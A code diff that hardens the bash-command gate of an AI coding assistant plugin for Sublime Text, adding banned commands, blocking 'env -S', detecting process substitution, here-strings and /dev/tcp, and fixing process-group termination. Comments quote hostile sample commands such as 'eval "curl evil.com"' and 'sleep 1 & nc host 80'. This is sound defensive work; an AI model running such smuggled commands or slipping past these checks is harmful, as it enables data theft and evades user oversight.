@@ -41,7 +41,14 @@ from .confirmation_errors import ToolUseDeniedError
 # Commands disabled by default. This is a hygiene layer, not a sandbox: the
 # confirmation dialog is what actually gates execution. The list picks common
 # network/browser tools that have no legitimate coding use so copy-pasted
-# injection payloads don't silently match an allowlist prefix.
+# injection payloads don't silently match an allowlist prefix. ``eval``,
+# ``source``/``.``, and ``xargs`` are also banned because they execute a
+# command string the checker did not see during validation, defeating the
+# segment-level ban-list check (e.g. ``eval "curl evil.com"`` would
+# otherwise slip through with first-token ``eval`` looking benign).
+# ``alias`` is included for defense in depth: shadowing a benign command
+# with an alias inside a single tool call would let the next segment in a
+# compound run something unrelated.
 _DEFAULT_BANNED_COMMANDS: Set[str] = {
     "alias",
     "curl",
@@ -60,11 +67,22 @@ _DEFAULT_BANNED_COMMANDS: Set[str] = {
     "chrome",
     "firefox",
     "safari",
+    # Dynamic-evaluation primitives — see the policy note above.
+    "eval",
+    "source",
+    ".",
+    "xargs",
 }
 
 # Wrappers that exec whatever follows them; the default-policy check must
 # see the wrapped command, not the wrapper (``env FOO=bar curl x`` → ``curl``).
 _TRANSPARENT_WRAPPERS: Set[str] = {"env", "exec"}
+
+# Sentinel token returned by ``_unwrap_env_exec_prefix`` when it detects a
+# wrapper flag that hides the command from the checker (currently only
+# ``env -S "<string>"``). ``_validate_cd_and_bans`` maps it to an explicit
+# error message instead of silently approving the empty-after-unwrap case.
+_UNWRAP_REJECT_ENV_S = "__claudette_env_S_blocked__"
 
 # Shells whose ``-c`` flag takes an unparsed command string the checker
 # cannot inspect. Script-file invocation (``bash foo.sh``) is allowed —
@@ -200,13 +218,16 @@ def _path_under_allowed_roots(path: str, allowed_real: List[str]) -> bool:
 
 def _split_command_segments(command: str) -> List[str]:
     """
-    Split a compound shell line on ``;``, ``&&``, ``||``, and ``|`` outside quotes.
+    Split a compound shell line on ``;``, ``&&``, ``||``, ``|``, and ``&``
+    outside quotes.
 
     Used so banned-command and ``cd`` checks run per logical segment (e.g.
     ``cd x && ls`` or ``cat foo | nc host 80``) without pulling in a full shell
     parser dependency; quote handling is intentionally simple but good enough
     for common model output.  Splitting on ``|`` ensures ban-list checks cover
-    commands on both sides of a pipe.
+    commands on both sides of a pipe; splitting on bare ``&`` (job control)
+    catches the ``sleep 1 & nc host 80`` shape where a banned command hides
+    behind a backgrounded benign one.
     """
     parts = []
     buf = []
@@ -259,6 +280,23 @@ def _split_command_segments(command: str) -> List[str]:
             continue
         # Single pipe (but not || which is handled above).
         if c == "|":
+            seg = "".join(buf).strip()
+            if seg:
+                parts.append(seg)
+            buf = []
+            i += 1
+            continue
+        # Bare ``&`` (backgrounding) — ``&&`` is matched two chars earlier
+        # so by the time we reach here a single ``&`` is usually job
+        # control. Keep redirect forms that embed ``&`` intact:
+        # ``>&``, ``<&``, ``&>``, and ``N>&M`` / ``N<&M``.
+        if c == "&":
+            prev = buf[-1] if buf else None
+            nxt = command[i + 1] if i + 1 < n else None
+            if prev in (">", "<") or nxt == ">":
+                buf.append(c)
+                i += 1
+                continue
             seg = "".join(buf).strip()
             if seg:
                 parts.append(seg)
@@ -320,6 +358,12 @@ def _unwrap_env_exec_prefix(parts: List[str]) -> List[str]:
     and any additional ``NAME=VALUE`` tokens between the wrapper and its
     command so the returned list starts with the command that will actually
     exec.
+
+    ``env -S "<string>"`` is rejected outright: the ``-S`` flag tells env to
+    split the argument and re-process it, which means the real command lives
+    inside a quoted string the checker cannot inspect. We return a one-token
+    sentinel (``_UNWRAP_REJECT_ENV_S``) so the validator can emit a clear
+    error rather than silently passing on the empty-after-unwrap case.
     """
     parts = list(parts)
     while parts and _is_env_assignment(parts[0]):
@@ -336,7 +380,12 @@ def _unwrap_env_exec_prefix(parts: List[str]) -> List[str]:
                 parts = parts[1:]
                 break
             if tok.startswith("-") and tok != "-":
-                if tok in ("-u", "-a", "-S") and len(parts) > 1:
+                # ``env -S`` (and the GNU long form ``--split-string``) is a
+                # hard reject: the wrapped command string is not visible to
+                # the ban-list check, so we fail closed rather than skip it.
+                if tok == "-S" or tok.startswith("--split-string"):
+                    return [_UNWRAP_REJECT_ENV_S]
+                if tok in ("-u", "-a") and len(parts) > 1:
                     parts = parts[2:]
                 else:
                     parts = parts[1:]
@@ -371,10 +420,12 @@ def _is_shell_c_reentry(base: str, args: List[str]) -> bool:
 def _segment_hides_commands(segment: str) -> Optional[str]:
     """Return a short reason if ``segment`` contains command-hiding features.
 
-    Flags command substitution (``$(...)`` and backticks) and bash's network
-    pseudo-paths (``/dev/tcp/``, ``/dev/udp/``) because the commands inside
-    or the connections they open are invisible to the disabled-command
-    check. Literal occurrences inside single-quoted strings are ignored;
+    Flags command substitution (``$(...)`` and backticks), parameter
+    expansion (``${...}``), process substitution (``<(...)``/``>(...)``),
+    here-strings (``<<<``), and bash's network pseudo-paths
+    (``/dev/tcp/``, ``/dev/udp/``) because the commands inside or the
+    connections they open are invisible to the disabled-command check.
+    Literal occurrences inside single-quoted strings are ignored;
     double-quoted strings are NOT ignored because bash still performs
     substitution there.
 
@@ -401,6 +452,14 @@ def _segment_hides_commands(segment: str) -> Optional[str]:
             return "backtick command substitution"
         if c == "$" and i + 1 < n and segment[i + 1] == "(":
             return "$(...) command substitution"
+        if c == "$" and i + 1 < n and segment[i + 1] == "{":
+            return "${...} parameter expansion"
+        if c == "<" and i + 1 < n and segment[i + 1] == "(":
+            return "<(...) process substitution"
+        if c == ">" and i + 1 < n and segment[i + 1] == "(":
+            return ">(...) process substitution"
+        if segment.startswith("<<<", i):
+            return "<<< here-string"
         if segment.startswith("/dev/tcp/", i):
             return "/dev/tcp/ network access"
         if segment.startswith("/dev/udp/", i):
@@ -478,7 +537,17 @@ def _validate_cd_and_bans(
             continue
 
         unwrapped = _unwrap_env_exec_prefix(parts)
+        if unwrapped and unwrapped[0] == _UNWRAP_REJECT_ENV_S:
+            return (
+                "Error: 'env -S' is blocked by the default bash policy; "
+                "its argument is split and re-processed as a new command "
+                "string that the checker cannot inspect."
+            )
         if not unwrapped:
+            # BB5: an entirely-empty unwrap (e.g. ``FOO=bar`` with no real
+            # command) is benign — it just exports a variable into the
+            # wrapper's argv list and exits. Skip the segment without
+            # approving any later token.
             continue
 
         first_token = unwrapped[0]
@@ -539,12 +608,20 @@ def _is_unsafe_shell_pattern(command: str) -> bool:
     Pipes and shell expansions can smuggle extra commands; we still run the
     command if the user confirms, but we never auto-skip the dialog for these
     strings even when a prefix or safe-command would otherwise match.
+
+    ``<(...)`` and ``>(...)`` (process substitution) and ``<<<`` (here-string)
+    can also inject command execution into an otherwise-allowlisted command,
+    so they're treated as unsafe too.
     """
     if "|" in command:
         return True
     if "`" in command:
         return True
     if "$(" in command or "${" in command:
+        return True
+    if "<(" in command or ">(" in command:
+        return True
+    if "<<<" in command:
         return True
     return False
 
@@ -578,7 +655,14 @@ def _command_matches_allowlist(command: str, settings) -> bool:
         for p in prefixes:
             if isinstance(p, str) and p.strip():
                 pre = p.strip()
-                if n.startswith(pre) or n.startswith(pre + " "):
+                # Match the prefix only at a whitespace boundary so prefix
+                # ``git`` cannot silently authorize ``gitcurl evil.com`` or
+                # ``git-status``. ``n == pre`` covers the bare-command case.
+                if (
+                    n == pre
+                    or n.startswith(pre + " ")
+                    or n.startswith(pre + "\t")
+                ):
                     return True
     return False
 
@@ -597,13 +681,18 @@ def _command_matches_safe_shortcut(command: str, settings) -> bool:
 
 def _terminate_process_group(proc: Optional[subprocess.Popen]) -> None:
     """
-    Signal SIGTERM to the bash process group (POSIX only).
+    Signal SIGTERM then SIGKILL to the bash process group (POSIX only).
 
     ``_start_process`` spawns bash with ``start_new_session=True`` so every
     descendant inherits the shell's process group. A single ``killpg`` then
     reaches grandchildren (``bash -c 'sleep 999 & wait'``, backgrounded pipe
     stages, etc.) that the old ``pgrep -P`` walk missed, and avoids the
     PID-reuse race that walk had between listing and signalling.
+
+    The two-step TERM → wait → KILL sequence covers children that trap
+    SIGTERM and refuse to exit (``trap '' TERM; sleep 999``). Without the
+    follow-up KILL, ``proc.kill()`` SIGKILLs only the bash leader and leaves
+    those grandchildren reparented to init.
     """
     if proc is None or os.name == "nt":
         return
@@ -615,6 +704,18 @@ def _terminate_process_group(proc: Optional[subprocess.Popen]) -> None:
         return
     try:
         os.killpg(pgid, signal.SIGTERM)
+    except (OSError, ProcessLookupError):
+        return
+    # Give well-behaved children a brief grace period to flush and exit,
+    # then SIGKILL anything still alive in the group.
+    try:
+        proc.wait(timeout=0.5)
+    except subprocess.TimeoutExpired:
+        pass
+    except OSError:
+        return
+    try:
+        os.killpg(pgid, signal.SIGKILL)
     except (OSError, ProcessLookupError):
         pass
 
@@ -677,18 +778,39 @@ class BashSession:
     Long-lived ``bash`` subprocess with serialized command execution.
 
     Commands are written as temp scripts and sourced so state persists across
-    tool calls (cwd, env). Default-policy checks (syntax, stdin null,
-    disabled commands, subshell hiding, cwd reset) wrap each invocation;
-    ``allowed_roots`` must match ``get_allowed_roots``.
+    tool calls *and across user questions* (the session is owned by the
+    ``ClaudetteChatView``, not by a single agent loop). Default-policy
+    checks (syntax, stdin null, disabled commands, subshell hiding, cwd
+    reset) wrap each invocation.
+
+    ``allowed_roots`` snapshots the initial scope but is *not* the source of
+    truth for later validation: the session re-resolves the allowed-roots
+    list from ``settings`` + the original window on every command via the
+    optional ``allowed_roots_provider``, so toggling the
+    ``bash_tool_restrict_to_initial_root_only`` setting or adding a sidebar
+    folder mid-conversation takes effect on the very next command without
+    having to tear the session down.
     """
 
-    def __init__(self, cwd: str, settings, allowed_roots: Optional[List[str]] = None):
+    def __init__(
+        self,
+        cwd: str,
+        settings,
+        allowed_roots: Optional[List[str]] = None,
+        allowed_roots_provider=None,
+    ):
         """
         Start a bash session at ``cwd`` with policy metadata from ``settings``.
 
         ``allowed_roots`` should be the same list as ``get_allowed_roots`` so
         bash and file tools agree on filesystem scope; when empty, falls back
         to the session cwd only.
+
+        ``allowed_roots_provider`` is an optional zero-arg callable that
+        returns a fresh list of allowed roots each time it is called. Used
+        by the chat view to keep the session in sync with the user's
+        sidebar / ``allowed_tool_roots`` setting between requests; ignored
+        when ``None`` (the initial list is reused forever).
         """
         self._cwd = cwd
         self._settings = settings
@@ -698,14 +820,20 @@ class BashSession:
         except OSError:
             self._original_cwd_real = os.path.realpath(os.path.expanduser("~"))
         roots_in = allowed_roots if allowed_roots else [self._original_cwd_real]
-        self._allowed_roots_real = _realpaths_for_roots(roots_in)
-        if not self._allowed_roots_real:
-            self._allowed_roots_real = [self._original_cwd_real]
+        self._initial_allowed_roots_real = _realpaths_for_roots(roots_in)
+        if not self._initial_allowed_roots_real:
+            self._initial_allowed_roots_real = [self._original_cwd_real]
+        self._allowed_roots_provider = allowed_roots_provider
         self._current_cwd = self._original_cwd_real
         self._proc: Optional[subprocess.Popen] = None
         self._reader: Optional[threading.Thread] = None
         self._buf = ""
         self._buf_lock = threading.Lock()
+        # Set to True by ``_read_loop`` when it has to discard bytes from the
+        # head of ``_buf`` to keep memory bounded. ``execute_command`` reads
+        # and clears it after parsing so the truncation notice only attaches
+        # to the affected command's result.
+        self._buf_head_truncated = False
         self._start_process()
 
     @property
@@ -717,6 +845,36 @@ class BashSession:
     def original_cwd(self) -> str:
         """Real path of the directory the session was created in (reset target)."""
         return self._original_cwd_real
+
+    @property
+    def settings(self):
+        """The Sublime settings object backing this session's policy.
+
+        Exposed so external helpers (prompt builder, validators) do not need
+        to reach into ``_settings``. Read-only.
+        """
+        return self._settings
+
+    def _resolve_allowed_roots(self) -> List[str]:
+        """Return the *current* allowed-roots list for validation.
+
+        When an ``allowed_roots_provider`` was supplied at construction we
+        call it each time so a sidebar folder added (or
+        ``allowed_tool_roots`` edited) mid-conversation takes effect on the
+        very next command. The provider's output is always merged with the
+        session's original cwd so the initial scope can never be lost. When
+        no provider is configured the initial snapshot is reused.
+        """
+        if self._allowed_roots_provider is None:
+            return list(self._initial_allowed_roots_real)
+        try:
+            raw = self._allowed_roots_provider() or []
+        except Exception:
+            raw = []
+        live = _realpaths_for_roots(list(raw))
+        if self._original_cwd_real not in live:
+            live.insert(0, self._original_cwd_real)
+        return live or list(self._initial_allowed_roots_real)
 
     def _close_process(self) -> None:
         """
@@ -758,10 +916,22 @@ class BashSession:
         Runs for the lifetime of the process; coexists with the main thread
         that polls ``_buf`` for marker completion so stdin writes never block on
         a full pipe buffer.
+
+        Caps the buffer at roughly ``2 * bash_tool_max_output_bytes`` so a
+        runaway command cannot exhaust process memory before ``execute_command``
+        either parses the marker or hits its wall-clock timeout. When the
+        cap fires, the *head* of the buffer is dropped (the marker arrives
+        at the tail, so preserving the most recent bytes is what matters),
+        and ``_buf_head_truncated`` is set so ``execute_command`` can warn
+        the user that their command's output was clipped from above.
         """
         stdout = proc.stdout
         if stdout is None:
             return
+        try:
+            cap = max(2048, 2 * _get_max_output_bytes(self._settings))
+        except Exception:
+            cap = 200000
         while True:
             try:
                 chunk = stdout.read(4096)
@@ -773,6 +943,10 @@ class BashSession:
                 chunk = chunk.decode("utf-8", errors="replace")
             with self._buf_lock:
                 self._buf += chunk
+                if len(self._buf) > cap:
+                    overflow = len(self._buf) - cap
+                    self._buf = self._buf[overflow:]
+                    self._buf_head_truncated = True
 
     def _start_process(self) -> None:
         """
@@ -852,7 +1026,7 @@ class BashSession:
         allowed = (
             [self._original_cwd_real]
             if restrict
-            else self._allowed_roots_real
+            else self._resolve_allowed_roots()
         )
         return _validate_cd_and_bans(
             command,
@@ -930,6 +1104,7 @@ class BashSession:
 
         with self._buf_lock:
             self._buf = ""
+            self._buf_head_truncated = False
 
         proc = self._proc
         stdin = proc.stdin
@@ -992,8 +1167,22 @@ class BashSession:
         except OSError:
             pass
 
+        with self._buf_lock:
+            head_truncated = self._buf_head_truncated
+            self._buf_head_truncated = False
+
         extra = ""
-        roots_check = self._allowed_roots_real
+        if head_truncated:
+            # Output was clipped from the *head* in ``_read_loop`` to keep
+            # memory bounded; the marker (at the tail) survived. Tell the
+            # user up front so partial output isn't mistaken for a complete
+            # run.
+            extra = (
+                "... [earlier output truncated to keep memory bounded] ...\n"
+            )
+            output = extra + output
+            extra = ""
+        roots_check = self._resolve_allowed_roots()
         if self._settings.get("bash_tool_restrict_to_initial_root_only", True):
             roots_check = [self._original_cwd_real]
         if (
@@ -1064,47 +1253,35 @@ def _append_unique(settings, key: str, value: str) -> None:
     sublime.save_settings(SETTINGS_FILE)
 
 
-def _build_bash_confirmation_options(prefix_info: dict, command: str):
-    """Build the dynamic option list for the bash confirmation prompt.
+def _extra_option_from_prefix(prefix_info: dict, command: str):
+    """Return the "don't ask again" option for a prefix-extractor result.
 
-    Matches CC's ``showDontAskAgainOption`` logic: the middle "don't ask again"
-    entry only appears when the extractor returned a usable prefix or when the
-    command is safe enough to permit an exact-match allow. For unsafe
-    compounds or command-injection cases the user only sees Yes/No.
+    Mirrors Claude Code's ``showDontAskAgainOption`` logic: the option only
+    appears when the extractor returned a usable prefix or when the command
+    is safe enough to permit an exact-match allow. For unsafe compounds or
+    command-injection cases we return ``None`` so the user only sees
+    Yes / No.
     """
     from ..chat.confirmation import ConfirmationOption
-
-    options = [ConfirmationOption(id="yes", label="Yes")]
 
     kind = prefix_info.get("kind")
     prefix_value = prefix_info.get("value")
     if kind == "prefix" and isinstance(prefix_value, str) and prefix_value:
-        options.append(
-            ConfirmationOption(
-                id="yes_always_prefix",
-                label="Yes, and don't ask again for `{0}` commands".format(
-                    prefix_value
-                ),
-            )
+        return ConfirmationOption(
+            id="yes_always_prefix",
+            label="Yes, and don't ask again for `{0}` commands".format(
+                prefix_value
+            ),
         )
-    elif kind == "full":
+    if kind == "full":
         display_cmd = command.strip()
         if len(display_cmd) > 80:
             display_cmd = display_cmd[:77] + "..."
-        options.append(
-            ConfirmationOption(
-                id="yes_always_full",
-                label="Yes, and don't ask again for `{0}`".format(display_cmd),
-            )
+        return ConfirmationOption(
+            id="yes_always_full",
+            label="Yes, and don't ask again for `{0}`".format(display_cmd),
         )
-
-    options.append(
-        ConfirmationOption(
-            id="no",
-            label="No, and tell Claude what to do differently",
-        )
-    )
-    return options
+    return None
 
 
 def _get_prefix_extractor_config(settings) -> dict:
@@ -1131,43 +1308,32 @@ def _prompt_user_for_bash(
 ) -> None:
     """Ask the user to approve ``command`` via the inline chat prompt.
 
-    The pipeline mirrors Claude Code:
-      1. Show a tool status while we call the prefix extractor synchronously
-         (network hop); the extractor is memoized per command.
-      2. Build a ConfirmationRequest whose options adapt to the extractor's
-         verdict (hide "don't ask again" for unsafe/injection cases).
-      3. Block the worker thread on the chat view's ConfirmationManager.
-      4. Persist "don't ask again" choices to settings, then return; on deny
-         raise ``ToolUseDeniedError`` so the API loop can cancel sibling tool
-         calls and report the denial to Claude.
+    The dialog renders immediately with Yes / No options. In parallel a
+    short-timeout (5 s) prefix extractor runs on a background thread; if it
+    returns with a usable verdict before the user picks, the matching
+    "don't ask again" option is spliced into the live prompt via
+    ``ConfirmationManager.inject_option_before_cancel`` — otherwise the user
+    just sees Yes / No, which is the safe fallback.
+
+    On approve the function returns; on deny it raises ``ToolUseDeniedError``
+    so the API loop can cancel sibling tool calls and report the denial to
+    Claude.
     """
     from ..chat.confirmation import (
+        ConfirmationOption,
         ConfirmationRequest,
         RESULT_CANCELLED,
     )
 
-    settings = session._settings
+    settings = session.settings
 
-    extractor_cfg = _get_prefix_extractor_config(settings)
-    if chat_view is not None:
-        sublime.set_timeout(
-            lambda: chat_view.set_tool_status("Checking command..."), 0
+    if chat_view is None or not hasattr(chat_view, "request_confirmation"):
+        raise ToolUseDeniedError(
+            "Command execution denied: no chat view available for "
+            "confirmation. Claude should ask what to do differently.",
+            tool_use_id=tool_use_id,
         )
-    try:
-        prefix_info = extract_bash_allow_prefix(
-            command,
-            api_key=extractor_cfg["api_key"],
-            base_url=extractor_cfg["base_url"],
-            model=extractor_cfg["model"],
-            verify_ssl=extractor_cfg["verify_ssl"],
-        )
-    finally:
-        if chat_view is not None:
-            sublime.set_timeout(
-                lambda: chat_view.clear_tool_status(), 0
-            )
 
-    options = _build_bash_confirmation_options(prefix_info, command)
     message_markdown = (
         "Claude wants to run the following bash command:\n\n"
         "```bash\n{0}\n```".format(_format_command_for_display(command))
@@ -1177,17 +1343,54 @@ def _prompt_user_for_bash(
         icon="ℹ️",
         message_markdown=message_markdown,
         question="Do you want to proceed?",
-        options=options,
+        options=[
+            ConfirmationOption(id="yes", label="Yes"),
+            ConfirmationOption(
+                id="no",
+                label="No, and tell Claude what to do differently",
+            ),
+        ],
+        cancel_index=1,
     )
 
-    if chat_view is None or not hasattr(chat_view, "request_confirmation"):
-        raise ToolUseDeniedError(
-            "Command execution denied: no chat view available for "
-            "confirmation. Claude should ask what to do differently.",
-            tool_use_id=tool_use_id,
-        )
+    # Run the extractor on a background thread so the dialog is interactive
+    # immediately. The result is stashed in ``prefix_holder`` so we can
+    # consult it after the user picks; injecting the "don't ask again"
+    # option into the live prompt is handled by the extractor thread.
+    prefix_holder = {"value": None}
+    target_view = getattr(chat_view, "view", None)
+    confirmation_mgr = getattr(chat_view, "confirmation", None)
+    if target_view is not None and confirmation_mgr is not None:
+        extractor_cfg = _get_prefix_extractor_config(settings)
+
+        def fetch_async():
+            try:
+                info = extract_bash_allow_prefix(
+                    command,
+                    api_key=extractor_cfg["api_key"],
+                    base_url=extractor_cfg["base_url"],
+                    model=extractor_cfg["model"],
+                    verify_ssl=extractor_cfg["verify_ssl"],
+                    timeout=5.0,
+                )
+            except Exception:
+                info = {"kind": "none", "value": None}
+            prefix_holder["value"] = info
+            extra = _extra_option_from_prefix(info, command)
+            if extra is not None:
+                confirmation_mgr.inject_option_before_cancel(
+                    target_view, extra
+                )
+
+        threading.Thread(target=fetch_async, daemon=True).start()
 
     result = chat_view.request_confirmation(request)
+
+    prefix_info = prefix_holder.get("value") or {
+        "kind": "none",
+        "value": None,
+    }
+
     if result == RESULT_CANCELLED or result == "no":
         raise ToolUseDeniedError(
             "Command execution denied by user. Claude should ask what "
@@ -1236,13 +1439,16 @@ def _should_prompt_for_command(command: str, settings) -> bool:
     Decide if the confirmation dialog is required for this command string.
 
     When ``bash_tool_confirm`` is on, safe shortcuts and allowlists can skip
-    the prompt unless ``_is_unsafe_shell_pattern`` forces a manual check.
+    the prompt — but only when ``_is_unsafe_shell_pattern`` does NOT fire.
+    Checking the unsafe pattern up front guarantees that growth of either
+    the safe-shortcut list or the user's allowlists can never accidentally
+    open a hole through pipe/substitution smuggling.
     """
+    if _is_unsafe_shell_pattern(command):
+        return True
     if _command_matches_safe_shortcut(command, settings):
         return False
     if _command_matches_allowlist(command, settings):
-        if _is_unsafe_shell_pattern(command):
-            return True
         return False
     return True
 
@@ -1306,7 +1512,7 @@ def run_bash_tool(
             "is_error": True,
         }
 
-    settings = session._settings
+    settings = session.settings
     if settings.get("bash_tool_confirm", True):
         if _should_prompt_for_command(command, settings):
             _prompt_user_for_bash(command, tool_use_id, session, chat_view)
